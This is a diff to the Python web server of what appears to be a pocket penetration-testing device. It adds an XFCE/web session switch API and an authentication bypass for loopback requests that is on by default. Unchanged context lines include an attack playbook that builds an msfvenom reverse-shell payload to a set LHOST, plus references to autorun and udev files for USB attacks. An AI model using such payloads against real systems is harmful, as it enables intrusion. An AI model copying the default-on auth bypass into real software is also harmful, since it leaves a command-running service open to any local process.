@@ -15,6 +15,7 @@ Environment variables:
   TAMA_USER       Basic-auth user        (default: no browser prompt)
   TAMA_PASSWORD   Basic-auth password    (default: no browser prompt)
   TAMA_REALM      Basic-auth realm       (default: H4CK3R T4M4G0TCH1)
+  TAMA_LOCAL_AUTH_BYPASS  trust loopback (default 1; use 0 to require auth there)
 """
 
 from __future__ import annotations
@@ -54,6 +55,9 @@ TAMA_TLS_KEY = os.environ.get("TAMA_TLS_KEY", str(ROOT / "tls" / "key.pem"))
 TAMA_USER = os.environ.get("TAMA_USER", "")
 TAMA_PASSWORD = os.environ.get("TAMA_PASSWORD", "")
 TAMA_REALM = os.environ.get("TAMA_REALM", "H4CK3R T4M4G0TCH1")
+LOCAL_AUTH_BYPASS = os.environ.get("TAMA_LOCAL_AUTH_BYPASS", "1").strip().lower() in (
+    "1", "true", "yes", "on",
+)
 MAX_BODY = 16 * 1024 * 1024
 
 ALLOWED_PATH_ROOTS = (
@@ -66,6 +70,12 @@ HONEYPOT_EVENTS: list[dict] = []
 HONEYPOT_LOCK = threading.Lock()
 HONEYPOT_SERVERS: dict[int, tuple[socket.socket, threading.Thread, threading.Event]] = {}
 HOME_DIR = Path("/root")
+SESSION_SWITCH = Path(
+    os.environ.get("TAMA_SESSION_SWITCH", "/usr/local/bin/tama-session-switch")
+)
+SESSION_MODE_FILE = Path(
+    os.environ.get("TAMA_SESSION_MODE_FILE", "/run/tamagotchi/session-mode")
+)
 
 
 class ApiError(Exception):
@@ -1276,6 +1286,54 @@ def settings_exec(data: dict) -> str:
     return output or "(пустой вывод)"
 
 
+def _process_matches(pattern: str) -> bool:
+    """True if a process cmdline matches pattern (pgrep without shell)."""
+    if not which("pgrep"):
+        return False
+    output = run(["pgrep", "-f", pattern], timeout=5, check=False)
+    return bool(output.strip()) and not output.startswith("команда не найдена")
+
+
+def desktop_status() -> dict:
+    """State of the real XFCE desktop / fullscreen web-shell session."""
+    mode = "web"
+    try:
+        saved = SESSION_MODE_FILE.read_text(encoding="utf-8").strip()
+        if saved in ("web", "desktop"):
+            mode = saved
+    except OSError:
+        pass
+
+    xfce = which("xfce4-session") or which("startxfce4")
+    return {
+        "mode": mode,
+        "desktop_env": "XFCE" if xfce else "не установлен",
+        "desktop_installed": bool(xfce),
+        "switch_installed": SESSION_SWITCH.is_file(),
+        "session_running": _process_matches("[t]ama-shell-session"),
+        "kiosk_running": _process_matches("tamagotchi-chromium"),
+        "display": os.environ.get("DISPLAY", ":0"),
+        "mode_file": str(SESSION_MODE_FILE),
+    }
+
+
+def desktop_switch(data: dict) -> dict:
+    """Switch the graphical session between the web shell and XFCE."""
+    mode = str(data.get("mode") or "").strip().lower()
+    if mode not in ("web", "desktop"):
+        raise ApiError("mode должен быть 'web' или 'desktop'")
+    if not SESSION_SWITCH.is_file():
+        raise ApiError(
+            "Переключатель сессии не установлен. Запустите "
+            "install-all.sh --gui на плате."
+        )
+    output = run([str(SESSION_SWITCH), mode], timeout=15, check=False)
+    time.sleep(0.2)
+    result = desktop_status()
+    result["output"] = output or f"Режим переключён: {mode}"
+    return result
+
+
 # --------------------------------------------------------------------------- #
 # Attack playbooks (whitelist only, no arbitrary shell from the browser)
 # --------------------------------------------------------------------------- #
@@ -1660,7 +1718,7 @@ echo "Подготовлено: $D/autorun.inf и $D/99-tamagotchi.rules"
         "description": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=[RENEGADE_IP] LPORT=4444",
         "default_variant": "msfvenom",
         "params": {
-            "lhost": {"label": "LHOST", "type": "host", "default": "192.168.1.36"},
+            "lhost": {"label": "LHOST", "type": "host", "default": "192.168.1.44"},
             "lport": {"label": "LPORT", "type": "port", "default": "4444"},
             "output": {"label": "Файл", "type": "path",
                        "default": "/tmp/tamagotchi-attacks/reverse.elf"},
@@ -2971,18 +3029,33 @@ class Handler(BaseHTTPRequestHandler):
             or query.get("token", [None])[0] == TOKEN
         )
 
+    def _is_local_request(self) -> bool:
+        try:
+            host = self.client_address[0]
+        except (AttributeError, IndexError, TypeError):
+            return False
+        return (
+            host == "::1"
+            or host.startswith("127.")
+            or host.startswith("::ffff:127.")
+        )
+
     def _check_access(self, query: dict) -> bool:
-        headers = self._auth_headers()
-        if not self._basic_authorized():
-            self._send(
-                401, {"ok": False, "error": "Требуется пароль"}, extra_headers=headers,
-            )
-            return False
-        if not self._authorized(query):
-            self._send(
-                401, {"ok": False, "error": "Неверный API token"}, extra_headers=headers,
-            )
-            return False
+        # The kiosk Chromium always opens https://localhost:8000/; requiring
+        # Basic Auth there would leave the 7" display on a login prompt.
+        local = LOCAL_AUTH_BYPASS and self._is_local_request()
+        if not local:
+            headers = self._auth_headers()
+            if not self._basic_authorized():
+                self._send(
+                    401, {"ok": False, "error": "Требуется пароль"}, extra_headers=headers,
+                )
+                return False
+            if not self._authorized(query):
+                self._send(
+                    401, {"ok": False, "error": "Неверный API token"}, extra_headers=headers,
+                )
+                return False
         return True
 
     def do_GET(self) -> None:
@@ -3009,6 +3082,8 @@ class Handler(BaseHTTPRequestHandler):
             self._send(200, {
                 "ok": True, "system": metrics, "output": metrics["output"],
             })
+        elif parsed.path == "/api/desktop/status":
+            self._send(200, {"ok": True, **desktop_status()})
         elif parsed.path == "/api/wireless/capture_file":
             name = query.get("file", [None])[0] or ""
             target = (CAPTURE_DIR / name).resolve()
@@ -3127,6 +3202,10 @@ class Handler(BaseHTTPRequestHandler):
         if path == "/api/system/metrics":
             metrics = system_metrics()
             return {"system": metrics, "output": metrics["output"]}
+        if path == "/api/desktop/status":
+            return desktop_status()
+        if path == "/api/desktop/switch":
+            return desktop_switch(data)
         if path == "/api/settings/info":
             return {"output": settings_info()}
         if path == "/api/settings/exec":
